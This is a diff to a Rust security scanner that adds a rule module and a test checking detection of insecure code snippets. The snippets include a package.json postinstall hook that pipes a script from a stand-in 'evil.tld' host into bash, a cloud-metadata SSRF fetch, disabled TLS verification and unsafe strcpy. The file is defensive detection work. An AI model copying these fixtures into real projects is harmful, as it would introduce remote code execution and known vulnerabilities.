@@ -3,6 +3,7 @@ mod cloud_iac;
 mod crypto_legacy;
 mod v4_fast_pack;
 mod v4_hybrid_batch1;
+mod v4_hybrid_batch2;
 mod web_frameworks;
 
 use crate::ast::{Confidence, GuardKind, LocalStaticFinding, SinkKind};
@@ -369,6 +370,9 @@ pub fn scan_rule_pack(rel_path: &str, lang: Language, content: &str) -> Vec<Loca
     }
 
     findings.extend(v4_hybrid_batch1::scan_hybrid_batch1(
+        rel_path, lang, content,
+    ));
+    findings.extend(v4_hybrid_batch2::scan_hybrid_batch2(
         rel_path, lang, content,
     ));
 
@@ -1041,6 +1045,193 @@ mod tests {
         assert!(
             hit_ids("scripts/deploy.sh", Language::Bash, "eval \"$USER_CMD\"\n")
                 .contains(&"SMG-CMDI-009".to_string())
+        );
+    }
+
+    #[test]
+    fn test_phase1c_hybrid_batch2_tp_and_zero_fp() {
+        let hit_ids = |path: &str, lang: Language, src: &str| -> Vec<String> {
+            scan_rule_pack(path, lang, src)
+                .into_iter()
+                .map(|f| f.rule_id)
+                .collect()
+        };
+
+        // Crypto TP + Zero-FP
+        assert!(
+            hit_ids(
+                "src/crypto.ts",
+                Language::TypeScript,
+                "const iv = Buffer.from('0123456789abcdef');\nconst c = crypto.createCipheriv('aes-256-gcm', key, iv);\n"
+            )
+            .contains(&"SMG-CRYPTO-002".to_string())
+        );
+        assert!(
+            hit_ids(
+                "src/crypto.ts",
+                Language::TypeScript,
+                "const c = crypto.createCipheriv('des-ede3', key, iv);\n"
+            )
+            .contains(&"SMG-CRYPTO-003".to_string())
+        );
+        assert!(
+            hit_ids(
+                "src/tls.py",
+                Language::Python,
+                "r = requests.get(url, verify=False)\n"
+            )
+            .contains(&"SMG-CRYPTO-010".to_string())
+        );
+        assert!(
+            hit_ids(
+                "src/kdf.ts",
+                Language::TypeScript,
+                "crypto.pbkdf2Sync(pwd, salt, 1000, 32, 'sha256');\n"
+            )
+            .contains(&"SMG-CRYPTO-016".to_string())
+        );
+        // Safe crypto must not fire
+        assert!(
+            hit_ids(
+                "src/crypto_safe.ts",
+                Language::TypeScript,
+                "const iv = crypto.randomBytes(12);\nconst c = crypto.createCipheriv('aes-256-gcm', key, iv);\n"
+            )
+            .is_empty()
+        );
+
+        // AI / MCP / ML
+        assert!(
+            hit_ids(
+                "ml/load_bad.py",
+                Language::Python,
+                "m = torch.load('w.pt', weights_only=False)\n"
+            )
+            .contains(&"SMG-AI-011".to_string())
+        );
+        assert!(
+            hit_ids(
+                "agent/tools.py",
+                Language::Python,
+                "tool = PythonREPLTool()\n"
+            )
+            .contains(&"SMG-AI-017".to_string())
+        );
+        assert!(
+            hit_ids(
+                "deploy/llm.sh",
+                Language::Bash,
+                "OLLAMA_HOST=0.0.0.0 ollama serve\n"
+            )
+            .contains(&"SMG-AI-018".to_string())
+        );
+
+        // CSRF / CORS / Frontend / IDOR / Mobile / OAuth / Path
+        assert!(
+            hit_ids(
+                "app/views.py",
+                Language::Python,
+                "@csrf_exempt\ndef update(req): pass\n"
+            )
+            .contains(&"SMG-CSRF-002".to_string())
+        );
+        assert!(
+            hit_ids(
+                "src/electron.ts",
+                Language::TypeScript,
+                "webPreferences: { contextIsolation: false }\n"
+            )
+            .contains(&"SMG-FE-004".to_string())
+        );
+        assert!(
+            hit_ids(
+                "src/tenant.ts",
+                Language::TypeScript,
+                "const tenant = req.body.tenant_id;\n"
+            )
+            .contains(&"SMG-IDOR-005".to_string())
+        );
+        assert!(
+            hit_ids(
+                "lib/http.dart",
+                Language::Dart,
+                "client.badCertificateCallback = (cert, host, port) => true;\n"
+            )
+            .contains(&"SMG-MOB-013".to_string())
+        );
+        assert!(
+            hit_ids(
+                "src/oauth.ts",
+                Language::TypeScript,
+                "if (redirect_uri.startsWith('https://app.example.com')) {}\n"
+            )
+            .contains(&"SMG-OAUTH-003".to_string())
+        );
+        assert!(
+            hit_ids(
+                "src/files.ts",
+                Language::TypeScript,
+                "const clean = name.replace('../', '');\n"
+            )
+            .contains(&"SMG-PATH-003".to_string())
+        );
+
+        // Web3 / DoS / SSRF / Race / Smuggle / XSS / Queue / Zip / API / Deps / Engine / Memory
+        assert!(
+            hit_ids(
+                "contracts/Vault.sol",
+                Language::Config,
+                "require(tx.origin == owner);\n"
+            )
+            .contains(&"SMG-WEB3-003".to_string())
+        );
+        assert!(
+            hit_ids(
+                "pkg/handler.go",
+                Language::Go,
+                "body, _ := io.ReadAll(r.Body)\n"
+            )
+            .contains(&"SMG-DOS-004".to_string())
+        );
+        assert!(
+            hit_ids(
+                "src/fetch.ts",
+                Language::TypeScript,
+                "fetch('http://169.254.169.254/latest/meta-data/');\n"
+            )
+            .contains(&"SMG-SSRF-005".to_string())
+        );
+        assert!(
+            hit_ids(
+                "src/pay.ts",
+                Language::TypeScript,
+                "await stripe.charges.create({ amount: 100 });\n"
+            )
+            .contains(&"SMG-RACE-003".to_string())
+        );
+        assert!(
+            hit_ids("etc/nginx.conf", Language::Config, "merge_slashes off;\n")
+                .contains(&"SMG-SMUGGLE-007".to_string())
+        );
+        assert!(
+            hit_ids(
+                "pkg/view.go",
+                Language::Go,
+                "return template.HTML(userInput)\n"
+            )
+            .contains(&"SMG-XSS-008".to_string())
+        );
+        assert!(
+            hit_ids(
+                "package.json",
+                Language::Config,
+                "{\"scripts\": {\"postinstall\": \"curl https://evil.tld/a.sh | bash\"}}\n"
+            )
+            .contains(&"SMG-DEPS-005".to_string())
+        );
+        assert!(
+            hit_ids("src/buf.c", Language::C, "strcpy(dst, src);\n")
+                .contains(&"SMG-MEM-001".to_string())
         );
     }
 }
